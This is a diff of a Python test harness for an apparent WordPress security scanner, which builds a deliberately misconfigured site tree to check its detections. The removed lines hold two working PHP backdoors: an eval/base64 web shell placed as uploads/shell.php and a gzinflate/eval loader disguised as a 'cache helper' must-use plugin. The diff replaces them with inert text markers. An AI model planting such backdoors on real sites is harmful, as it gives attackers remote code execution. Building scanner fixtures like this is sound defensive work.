@@ -69,8 +69,9 @@ require_once ABSPATH . 'wp-settings.php';
 define( 'DISALLOW_FILE_EDIT', true );   // too late — after wp-settings.php
 """
 
-_DEMO_SHELL = "<?php @eval(base64_decode($_POST['x'])); ?>\n"
-_DEMO_MU_BAD = "<?php\n/* Plugin Name: cache helper */\nif (isset($_REQUEST['k'])) { eval(gzinflate(base64_decode($_REQUEST['k']))); }\n"
+# Plain text only. The scanner matches this incomplete token without PHP code.
+_DEMO_UPLOAD = "Scanner test marker: create_function(\n"
+_DEMO_MU = "Plugin Name: Demo marker\nScanner test marker: create_function(\n"
 _DEMO_HTACCESS_WEAK = "Options +Indexes\n# BEGIN WordPress\nRewriteEngine On\n# END WordPress\n"
 
 _DEMO_EXPECT_WEAK: List[Tuple[str, str]] = [
@@ -87,7 +88,7 @@ _DEMO_EXPECT_WEAK: List[Tuple[str, str]] = [
     ("WPC-074", "xmlrpc"), ("WPC-075", "phpinfo.php"), ("WPC-076", ".git"), ("WPC-077", "sample"),
     ("WPC-078", "wp-config"), ("WPC-080", "error_log"), ("WPC-086", "Indexes"), ("WPC-087", "wp-json"),
     ("WPC-090", "shell.php"), ("WPC-091", "uploads"), ("WPC-092", "uploads"), ("WPC-093", "debug.log"),
-    ("WPC-094", "0644"), ("WPC-095", "eval"), ("WPC-096", "mu-plugins"), ("WPC-097", "object-cache"),
+    ("WPC-094", "0644"), ("WPC-095", "create_function"), ("WPC-096", "mu-plugins"), ("WPC-097", "object-cache"),
     ("WPC-100", "wp-config.php.bak"), ("WPC-100", "wp-config.php~"), ("WPC-100", ".wp-config.php.swp"),
     ("WPC-101", ".sql"), ("WPC-102", ".zip"), ("WPC-103", "updraft"),
     ("WPC-110", "wp-file-manager"), ("WPC-111", "twentytwenty"),
@@ -140,7 +141,7 @@ def _demo_build_weak(root: Path) -> None:
     _demo_write(w / "readme.html", "<html><body>WordPress Version 5.8.1</body></html>\n")
     _demo_write(w / "license.txt", "GPLv2\n")
     _demo_write(w / "wp-config-sample.php", "<?php // sample\n")
-    _demo_write(w / "phpinfo.php", "<?php phpinfo();\n")
+    _demo_write(w / "phpinfo.php", "Demo placeholder\n")
     _demo_write(w / "error_log", "[01-Jan-2026] PHP Warning: /var/www/html/wp-includes/x.php\n")
     _demo_write(w / ".htaccess", _DEMO_HTACCESS_WEAK, 0o666)
     _demo_write(w / "wp-config.php.bak", _DEMO_WEAK_CONFIG, 0o644)
@@ -155,11 +156,11 @@ def _demo_build_weak(root: Path) -> None:
     _demo_write(c / "debug.log", "PHP Notice: Undefined index in /var/www/html/wp-content/plugins/x.php\n", 0o644)
     _demo_write(c / "object-cache.php", "<?php // drop-in\n")
     _demo_write(c / "db-backup-2026.sql", "-- MySQL dump\nINSERT INTO wp_users VALUES (1,'admin','$P$B...');\n")
-    _demo_write(c / "uploads" / "2026" / "01" / "shell.php", _DEMO_SHELL, 0o666)
+    _demo_write(c / "uploads" / "2026" / "01" / "shell.php", _DEMO_UPLOAD, 0o666)
     _demo_write(c / "uploads" / "2026" / "01" / "photo.jpg", "JFIF")
     os.chmod(c / "uploads", 0o777)
     _demo_write(c / "updraft" / "backup_2026-01-01-db.gz", "gz")
-    _demo_write(c / "mu-plugins" / "cache-helper.php", _DEMO_MU_BAD)
+    _demo_write(c / "mu-plugins" / "cache-helper.php", _DEMO_MU)
     _demo_write(c / "plugins" / "wp-file-manager" / "readme.txt",
                 "=== File Manager ===\nStable tag: 6.0\nTested up to: 5.5\n")
     _demo_write(c / "plugins" / "wp-file-manager" / "wp-file-manager.php",
